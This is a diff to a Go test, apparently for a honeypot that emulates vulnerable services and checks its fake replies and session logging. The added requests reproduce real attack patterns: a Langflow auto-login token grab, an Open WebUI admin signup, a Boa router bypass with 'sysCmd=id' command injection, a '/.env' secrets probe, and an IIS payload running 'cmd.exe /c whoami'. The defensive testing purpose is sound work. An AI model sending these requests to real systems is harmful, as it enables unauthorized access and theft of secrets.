@@ -310,6 +310,38 @@ func TestUniversalExploitSurfaceAcrossPersona(t *testing.T) {
 		!strings.Contains(lf.Body.String(), "abp_e79293e4f61") {
 		t.Errorf("Langflow probe => %d %v %q", lf.Code, lf.Header(), lf.Body.String())
 	}
+	auto := do(http.MethodGet, "/api/v1/auto_login", "", nil)
+	if auto.Code != http.StatusOK || auto.Header().Get("Server") != "uvicorn" ||
+		!strings.Contains(auto.Body.String(), `"access_token"`) {
+		t.Errorf("Langflow auto-login => %d %v %q", auto.Code, auto.Header(), auto.Body.String())
+	}
+
+	openWebUIBody := `{"name":"admin","email":"admin@example.test","password":"Pwn3d!2026x"}`
+	signup := do(http.MethodPost, "/api/v1/auths/signup", openWebUIBody, map[string]string{"Content-Type": "application/json"})
+	signin := do(http.MethodPost, "/api/v1/auths/signin", openWebUIBody, map[string]string{"Content-Type": "application/json"})
+	if signup.Code != http.StatusOK || signin.Code != http.StatusOK || !strings.Contains(signin.Body.String(), `"role":"admin"`) {
+		t.Errorf("Open WebUI auth => signup=%d %q signin=%d %q", signup.Code, signup.Body.String(), signin.Code, signin.Body.String())
+	}
+
+	boaProbe := do(http.MethodGet, "/boaform/adminformLogout//boaform/admin/login.asp", "", nil)
+	boaBody := "submit-url=/syscmd.asp&sysCmd=id&save=Apply"
+	boaCommand := do(http.MethodPost, "/boaform/adminformLogout//boaform/admin/formSysCmd", boaBody,
+		map[string]string{"Content-Type": "application/x-www-form-urlencoded"})
+	if boaProbe.Code != http.StatusOK || boaProbe.Header().Get("Server") != "Boa/0.94.14rc21" ||
+		boaCommand.Code != http.StatusFound {
+		t.Errorf("Boa bypass => probe=%d %v command=%d %v", boaProbe.Code, boaProbe.Header(), boaCommand.Code, boaCommand.Header())
+	}
+
+	msi := do(http.MethodGet, "/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest", "", nil)
+	if msi.Code != http.StatusOK || !strings.Contains(msi.Header().Get("Server"), "ScreenConnect/23.9.7") ||
+		!strings.Contains(msi.Body.String(), "ScreenConnect Client") {
+		t.Errorf("ScreenConnect probe => %d %v %.80q", msi.Code, msi.Header(), msi.Body.String())
+	}
+
+	secret := do(http.MethodGet, "/.env", "", nil)
+	if secret.Code != http.StatusOK || !strings.Contains(secret.Body.String(), "DB_PASSWORD=") {
+		t.Errorf("secret probe => %d %v %.200q", secret.Code, secret.Header(), secret.Body.String())
+	}
 
 	nemesTarget := "/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8" +
 		"System.Diagnostics.Process.Start(%E2%80%9Dcmd.exe%E2%80%9D,%E2%80%9D/c%20whoami%E2%80%9D)%E2%80%A8End%20Sub%E2%80%A8%23End%20If"
@@ -319,16 +351,23 @@ func TestUniversalExploitSurfaceAcrossPersona(t *testing.T) {
 	}
 
 	for method, user := range map[string]string{
-		"https/nextjs-action":     "portal",
-		"https/langflow-validate": "langflow",
-		"https/iis-nemesiis":      "DefaultAppPool",
+		"https/nextjs-action":       "portal",
+		"https/langflow-validate":   "langflow",
+		"https/langflow-auto-login": "langflow",
+		"https/openwebui-signup":    "admin",
+		"https/openwebui-signin":    "admin",
+		"https/boa-probe":           "root",
+		"https/netlink-gpon-rce":    "root",
+		"https/screenconnect-probe": "SYSTEM",
+		"https/secret-file-probe":   "anonymous",
+		"https/iis-nemesiis":        "DefaultAppPool",
 	} {
 		if !sessionAs(t, st, method, user) {
 			t.Errorf("no %s session as %s", method, user)
 		}
 	}
 	records, err := st.ListUnsyncedRequestRecords(t.Context(), 10)
-	if err != nil || len(records) != 3 {
+	if err != nil || len(records) != 10 {
 		t.Fatalf("request records = %d, err=%v", len(records), err)
 	}
 	for _, record := range records {
